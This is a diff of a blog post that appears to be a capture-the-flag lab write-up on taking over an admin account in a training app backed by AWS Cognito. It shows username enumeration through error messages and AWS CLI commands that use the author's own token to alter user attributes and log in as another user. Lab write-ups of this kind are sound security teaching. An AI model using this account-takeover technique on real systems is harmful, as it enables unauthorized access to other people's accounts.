@@ -7,33 +7,34 @@ tags:
   - cyberStuff
   - hacksmarter
 title: HackSmarted - Incognito Trave
-date: 2026-12-03T14:26:02.366Z
+date: 2026-12-03T13:51:27.054Z
 lastmod: 2026-12-03T14:26:02.366Z
 ---
 link:https://www.hacksmarter.org/courses/10115bdd-ca15-49c4-b34c-670645fc55ab/take/incognito-travel
 
 desc :
+
 ```
  Incognito Travel is rolling out a new authentication process for their flagship travel application. Before deploying to production, they have contracted Hack Smarter to rigorously test the new authentication flow. The target application leverages Amazon Cognito to handle its identity and access management.
 
 Can you take over the admin's account?
 ```
-we have a url for the initial access 
-inspecting the url we see the following :
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203155305.png)
-we get a user email address already , cool 
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203155439.png)
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203155543.png)
-we can see that cory@hacksmarter.hsm is a legit username , according to the error messages 
-we can create an account by pressing `Request Access` 
-also very important when we create the account , dont forget the password
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203155735.png)
-we can see to tokens inside the Application tab.
-we can observe that the app uses AWS cognito , which is a aws sercive that handles users creating accounts ,log in , permissions and stuff like that.
-It is quite complex behind this but it is out of the lab scope , for know we have to know that it has two main parts:User Pools and Identity Pools. 
 
+we have a url for the initial access\
+inspecting the url we see the following :\
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203155305.png)\
+we get a user email address already , cool\
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203155439.png)\
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203155543.png)\
+we can see that cory@hacksmarter.hsm is a legit username , according to the error messages\
+we can create an account by pressing `Request Access`\
+also very important when we create the account , dont forget the password\
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203155735.png)\
+we can see to tokens inside the Application tab.\
+we can observe that the app uses AWS cognito , which is a aws sercive that handles users creating accounts ,log in , permissions and stuff like that.\
+It is quite complex behind this but it is out of the lab scope , for know we have to know that it has two main parts:User Pools and Identity Pools.
 
-As any other service , it can also be misconfigured as presented in this article :
+As any other service , it can also be misconfigured as presented in this article :\
 https://www.cobalt.io/blog/full-account-takeover-via-aws-cognito-misconfiguration
 
 We will follow the steps provided here for this exploatation .
@@ -58,9 +59,9 @@ Next, we retrieve the user's information from AWS Cognito.
 }
 ```
 
-now we will set Cory account password to our account password , 
+now we will set Cory account password to our account password ,
 
-```bash 
+```bash
 ┌──(k㉿kali)-[~]
 └─ aws cognito-idp update-user-attributes \
 --region us-east-1 \
@@ -76,7 +77,9 @@ now we will set Cory account password to our account password ,
     ]
 }
 ```
-now to check it 
+
+now to check it
+
 ```bash
 ┌──(k㉿kali)-[~]
 └─ aws cognito-idp get-user --region us-east-1 --access-token $TOKEN
@@ -94,9 +97,10 @@ now to check it
     ]
 }
 ```
-and we can log in with into cory account with our password 
 
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203162323.png)
-and we got the flag
-![](/images/blog-ul-meu/static/Pasted%20image%2020261203162555.png)
-done 
+and we can log in with into cory account with our password
+
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203162323.png)\
+and we got the flag\
+![](/images/blog-ul-meu/static/Pasted%20image%2020261203162555.png)\
+done
